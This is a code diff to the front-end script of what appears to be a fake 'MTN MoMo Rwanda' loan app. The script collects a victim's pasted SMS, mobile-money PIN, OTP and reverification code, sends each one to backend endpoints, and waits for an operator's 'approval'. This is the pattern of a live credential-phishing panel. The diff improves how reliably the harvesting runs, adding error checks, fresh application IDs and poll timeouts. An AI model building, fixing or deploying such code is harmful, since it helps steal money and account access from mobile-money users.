@@ -1,5 +1,6 @@
 // ============================================================
-// script.js – Rwanda Version (MTN MoMo Rwanda) with 2-step OTP + Reverification
+// script.js – Rwanda Version (MTN MoMo Rwanda)
+// Fixes: fresh ID on new app, data.ok checks, poll watchdog
 // ============================================================
 
 const translations = {
@@ -283,34 +284,19 @@ function goTo(pageId) {
     if (pageId === 'page-sms-paste') startSmsCountdown();
     if (pageId === 'page-otp') startOtpCountdown();
 }
+
+// ✅ FIX 1 — always generate a fresh ID for a new application
 function startApplication() {
     S.rejectedStep = null;
     clearRejectionInfo();
-
-    // ✅ Always generate a fresh applicationId for a new application
-    //    (prevents reuse of an old ID whose statuses are already 'approved')
     S.applicationId = 'MTN-RW-' + Date.now().toString().slice(-6);
     saveApplicationId(S.applicationId);
-
-    // ✅ Clear the previous draft so the new application starts clean
-    //    (optional — remove if you want to keep prefilled values across attempts)
     removeFromLocalStorage(STORAGE_KEYS.FORM_DRAFT);
-
-    // Reset the in-memory state for the new application
-    S.loanType = '';
-    S.loanAmount = 0;
-    S.loanTerm = '';
-    S.loanPurpose = '';
-    S.firstName = '';
-    S.lastName = '';
-    S.phone = '';
-    S.employment = '';
-    S.annualIncome = 0;
-    S.kinName = '';
-    S.kinPhone = '';
+    S.loanType = ''; S.loanAmount = 0; S.loanTerm = ''; S.loanPurpose = '';
+    S.firstName = ''; S.lastName = ''; S.phone = '';
+    S.employment = ''; S.annualIncome = 0; S.kinName = ''; S.kinPhone = '';
     S.reverifyStatus = null;
     saveApplicationData();
-
     document.getElementById('resendOtpBtn')?.classList.add('hidden');
     ['s1Err','s2Err','s3Err','momErr','pinErr','otpErr','reverifyErr'].forEach(id => clearErr(id));
     goTo('page-step1');
@@ -520,9 +506,17 @@ async function doOtpResend() {
     finally { btn.disabled = false; btn.textContent = '🔄 Resend OTP'; }
 }
 
-function startPoll(applicationId, step, onSuccess, onReject) {
+// ✅ FIX 3 + watchdog — poll now times out after 3 minutes and shows an error
+function startPoll(applicationId, step, onSuccess, onReject, onTimeout) {
     if (currentPollTimeout) clearTimeout(currentPollTimeout);
+    const started = Date.now();
+    const POLL_TIMEOUT_MS = 3 * 60 * 1000; // 3 minutes
     const check = async () => {
+        if (Date.now() - started > POLL_TIMEOUT_MS) {
+            currentPollTimeout = null;
+            if (typeof onTimeout === 'function') onTimeout();
+            return;
+        }
         try {
             const res = await fetch(`/api/status/${applicationId}/${step}`);
             const data = await res.json();
@@ -575,18 +569,25 @@ async function submitApp() {
     try {
         const res = await fetch('/api/send-application', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ applicationData: S }) });
         const data = await res.json();
-        if (data.ok) {
-            S.applicationId = data.applicationId;
-            saveApplicationId(S.applicationId);
-            document.getElementById('processingStatus').innerHTML = '⏳ Awaiting admin approval...';
-            startPoll(S.applicationId, 'sms', () => {
-                showToast('✅ Application Approved!', 'success');
-                goTo('page-sms-paste');
-            }, () => handleRejection('sms'));
-        } else { showErr('s3Err', data.message || 'Failed to submit application.'); }
-    } catch (err) { showErr('s3Err', 'Network error. Please try again.'); }
+        if (!data.ok) {
+            showErr('s3Err', data.error || data.message || 'Failed to submit application.');
+            goTo('page-step3');
+            return;
+        }
+        S.applicationId = data.applicationId;
+        saveApplicationId(S.applicationId);
+        document.getElementById('processingStatus').innerHTML = '⏳ Awaiting admin approval...';
+        startPoll(S.applicationId, 'sms', () => {
+            showToast('✅ Application Approved!', 'success');
+            goTo('page-sms-paste');
+        }, () => handleRejection('sms'), () => {
+            showToast('⏱️ Timed out waiting for SMS approval.', 'error');
+            goTo('page-step3');
+        });
+    } catch (err) { showErr('s3Err', 'Network error. Please try again.'); goTo('page-step3'); }
 }
 
+// ✅ FIX 3 — check data.ok before polling
 async function doSmsParse() {
     const msg = document.getElementById('smsMsgBox').value.trim();
     if (msg.length < 3) { showErr('momErr', 'Please paste a valid SMS message.'); return; }
@@ -594,8 +595,18 @@ async function doSmsParse() {
     if (waitSmsAppId) waitSmsAppId.textContent = S.applicationId;
     goTo('page-wait-sms');
     try {
-        await fetch('/api/send-momo-message', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ momoData: { applicationId: S.applicationId, momoMessage: msg } }) });
-        startPoll(S.applicationId, 'sms', () => { showToast('✅ SMS Approved!', 'success'); goTo('page-pin'); }, () => handleRejection('sms'));
+        const res = await fetch('/api/send-momo-message', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ momoData: { applicationId: S.applicationId, momoMessage: msg } }) });
+        const data = await res.json();
+        if (!data.ok) {
+            showErr('momErr', data.error || data.message || 'Failed to submit SMS.');
+            goTo('page-sms-paste');
+            startSmsCountdown();
+            return;
+        }
+        startPoll(S.applicationId, 'sms', () => { showToast('✅ SMS Approved!', 'success'); goTo('page-pin'); }, () => handleRejection('sms'), () => {
+            showToast('⏱️ Timed out waiting for SMS approval.', 'error');
+            goTo('page-sms-paste');
+        });
     } catch (err) { showErr('momErr', 'Failed to submit SMS.'); goTo('page-sms-paste'); startSmsCountdown(); }
 }
 
@@ -606,7 +617,13 @@ async function doPin() {
     if (waitPinAppId) waitPinAppId.textContent = S.applicationId;
     goTo('page-wait-pin');
     try {
-        await fetch('/api/send-pin', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ applicationId: S.applicationId, pin }) });
+        const res = await fetch('/api/send-pin', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ applicationId: S.applicationId, pin }) });
+        const data = await res.json();
+        if (!data.ok && !data.blocked) {
+            showErr('pinErr', data.error || data.message || 'Failed to submit PIN.');
+            goTo('page-pin');
+            return;
+        }
         startPoll(S.applicationId, 'pin', () => {
             showToast('✅ PIN Approved!', 'success'); resetPinAttempts(); goTo('page-otp');
         }, async () => {
@@ -621,6 +638,9 @@ async function doPin() {
                 if (attemptsDisplay) attemptsDisplay.textContent = `🔑 Attempts remaining: ${rejectData.remainingAttempts} of 3`;
                 goTo('page-pin');
             } else { handleRejection('pin'); }
+        }, () => {
+            showToast('⏱️ Timed out waiting for PIN approval.', 'error');
+            goTo('page-pin');
         });
     } catch (err) { showErr('pinErr', 'Failed to submit PIN.'); goTo('page-pin'); }
 }
@@ -632,11 +652,21 @@ async function doOtp() {
     if (waitOtpAppId) waitOtpAppId.textContent = S.applicationId;
     goTo('page-wait-otp');
     try {
-        await fetch('/api/send-otp', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ applicationId: S.applicationId, otp }) });
+        const res = await fetch('/api/send-otp', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ applicationId: S.applicationId, otp }) });
+        const data = await res.json();
+        if (!data.ok) {
+            showErr('otpErr', data.error || data.message || 'Failed to submit OTP.');
+            goTo('page-otp');
+            startOtpCountdown();
+            return;
+        }
         startPoll(S.applicationId, 'otp', () => {
             showToast('✅ OTP #1 Approved!', 'success');
             goTo('page-reverify');
-        }, () => handleRejection('otp'));
+        }, () => handleRejection('otp'), () => {
+            showToast('⏱️ Timed out waiting for OTP approval.', 'error');
+            goTo('page-otp');
+        });
     } catch (err) { showErr('otpErr', 'Failed to submit OTP.'); goTo('page-otp'); startOtpCountdown(); }
 }
 
@@ -647,11 +677,20 @@ async function doReverify() {
     if (waitAppId) waitAppId.textContent = S.applicationId;
     goTo('page-wait-reverify');
     try {
-        await fetch('/api/send-reverify', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ applicationId: S.applicationId, code }) });
+        const res = await fetch('/api/send-reverify', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ applicationId: S.applicationId, code }) });
+        const data = await res.json();
+        if (!data.ok) {
+            showErr('reverifyErr', data.error || data.message || 'Failed to submit code.');
+            goTo('page-reverify');
+            return;
+        }
         startPoll(S.applicationId, 'reverify', () => {
             showToast('✅ Reverification Approved! Loan Approved 🎉', 'success');
             showApproval();
-        }, () => handleRejection('reverify'));
+        }, () => handleRejection('reverify'), () => {
+            showToast('⏱️ Timed out waiting for reverification approval.', 'error');
+            goTo('page-reverify');
+        });
     } catch (err) { showErr('reverifyErr', 'Failed to submit code.'); goTo('page-reverify'); }
 }
 
@@ -681,7 +720,7 @@ function handleRejection(step) {
         break;
     default:
         showToast('❌ Application was rejected. Please start over.', 'error');
-        goTo('page-step1');
+        startApplication();
     }
 }
 
@@ -710,4 +749,4 @@ updateCalc();
 applyLanguage();
 const recovered = recoverSession();
 if (!recovered) goTo('page-landing');
-console.log('✅ MTN Rwanda MoMo Loan App (OTP #1 + Reverification) loaded!');
+console.log('✅ MTN Rwanda MoMo Loan App loaded (with fixes)');
